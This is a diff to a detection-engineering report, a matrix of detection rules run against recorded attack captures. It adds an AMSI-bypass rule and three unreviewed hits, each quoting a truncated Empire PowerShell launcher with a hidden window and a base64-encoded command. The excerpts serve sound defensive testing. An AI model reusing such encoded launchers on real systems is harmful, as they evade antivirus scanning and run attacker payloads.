@@ -4,18 +4,18 @@
 
 The test suite proves each rule **fires** on the attack it claims. This matrix proves the other half: every rule runs, unchanged, against **every** recorded capture in the repository, and must stay silent on attacks it does not claim, unless the capture genuinely contains its behaviour. A rule that returned every event would fill this page with false positives.
 
-Last run: **2026-12-12 12:03 UTC** on Kustainer (Azure Data Explorer emulator). 12 detections × 19 captures = 228 runs.
+Last run: **2026-12-12 13:10 UTC** on Kustainer (Azure Data Explorer emulator). 13 detections × 19 captures = 247 runs.
 
 | Result | Count | Meaning |
 |---|---|---|
-| · silent | 164 | ran on another technique's capture and returned nothing |
+| · silent | 174 | ran on another technique's capture and returned nothing |
 | TP: true positive | 1 | fired on another capture that genuinely contains the behaviour (reviewed, reason below) |
 | FP: false positive | 0 | fired where it should not: a rule bug, tracked below |
-| REVIEW: to review | 0 | fired on another capture, not yet classified |
-| – no data | 40 | the capture has none of the tables the rule reads; proves nothing either way |
-| own: own capture | 23 | the capture the rule's own tests use (see the README coverage table) |
+| REVIEW: to review | 3 | fired on another capture, not yet classified |
+| – no data | 42 | the capture has none of the tables the rule reads; proves nothing either way |
+| own: own capture | 27 | the capture the rule's own tests use (see the README coverage table) |
 
-**Cross-capture precision: 165 of 165 runs with data were silent or genuine hits.**
+**Cross-capture precision: 175 of 178 runs with data were silent or genuine hits (3 still to review).**
 
 ## Matrix
 
@@ -23,6 +23,7 @@ Columns are captures (key below). Cell = result; for fires, the row count.
 
 | Detection | C1 | C2 | C3 | C4 | C5 | C6 | C7 | C8 | C9 | C10 | C11 | C12 | C13 | C14 | C15 | C16 | C17 | C18 | C19 |
 |---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|---|
+| `amsi_bypass_runtime_tampering` | · | · | · | · | – | · | **own 1** | **own 1** | REVIEW 1 | **own 1** | · | · | · | REVIEW 1 | REVIEW 1 | – | **own 1** | · | · |
 | `ingress_tool_transfer_native` | **own 1** | · | · | · | – | · | · | · | · | · | · | · | · | · | · | – | · | · | · |
 | `lolbin_ingress_transfer` | **own 1** | · | · | · | – | · | · | · | · | · | · | · | · | · | · | – | · | · | · |
 | `lsass_credential_theft` | · | · | · | · | – | · | · | · | · | · | · | · | · | · | · | – | · | **own 2** | · |
@@ -63,6 +64,18 @@ Columns are captures (key below). Cell = result; for fires, the row count.
 ## Cross-capture hits
 
 Each hit on a capture the rule does not claim, with what it returned and the reviewed verdict.
+
+### `amsi_bypass_runtime_tampering` on `empire_ninjacopy_dumping_ntds_dit_file`: not yet reviewed
+
+- **what:** `powershell -noP -sta -w 1 -enc  SQBmACgAJABQAFMAVgBlAHIAcwBpAG8AbgBUAGEAYgBsAGUALgBQAFMAVgBlAHIAcwBpAG8AbgAuAE0AYQBqAG8AcgAgAC0AZwBlACAAMwApAHsAJABSAGUAZgA9AFsAUgBlAGYAXQAuAEEAcwBzAGUAbQBiAGwAeQAuAEcAZQB0AFQAeQBwAGUAKAAn` · **why:** `ACTION: Triage DC01.pandalab.com (AMSI_Reflection_Field_Tamper, Score: 140). WHY: encoded, dynamic exec, string mutation, , hidden window, . PIVOT: Inspect DeviceName='DC01.pandalab.com' and AccountName='Administrator' a` · **by:** `launcher.exe` · **score:** `140`
+
+### `amsi_bypass_runtime_tampering` on `empire_smbexec_dcerpc_smb_svcctl`: not yet reviewed
+
+- **what:** `C:\Windows\System32\WindowsPowershell\v1.0\powershell  -noP -sta -w 1 -enc  SQBGACgAJABQAFMAVgBFAFIAcwBpAG8ATgBUAGEAQgBMAEUALgBQAFMAVgBFAHIAcwBJAE8AbgAuAE0AYQBqAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAEUAZgBdAC4A` · **why:** `ACTION: Triage WORKSTATION6.theshire.local (AMSI_Reflection_Field_Tamper, Score: 155). WHY: encoded, dynamic exec, string mutation, parent cmd.exe, hidden window, . PIVOT: Inspect DeviceName='WORKSTATION6.theshire.local'` · **by:** `cmd.exe` · **score:** `155`
+
+### `amsi_bypass_runtime_tampering` on `empire_uac_shellapi_fodhelper`: not yet reviewed
+
+- **what:** `"C:\windows\System32\WindowsPowerShell\v1.0\powershell.exe" -NoP -NonI -W Hidden -enc SQBGACgAJABQAFMAVgBFAFIAUwBJAE8AbgBUAEEAQgBsAEUALgBQAFMAVgBFAFIAUwBpAG8ATgAuAE0AQQBKAE8AUgAgAC0AZwBlACAAMwApAHsAJAA2ADgANgA2AD0AWwBSAG` · **why:** `ACTION: Triage WORKSTATION5.theshire.local (AMSI_Reflection_Field_Tamper, Score: 140). WHY: encoded, dynamic exec, string mutation, , hidden window, . PIVOT: Inspect DeviceName='WORKSTATION5.theshire.local' and AccountNa` · **by:** `powershell.exe` · **score:** `140`
 
 ### `ntds_credential_dumping` on `cmd_psexec_lsa_secrets_dump`: true positive
 
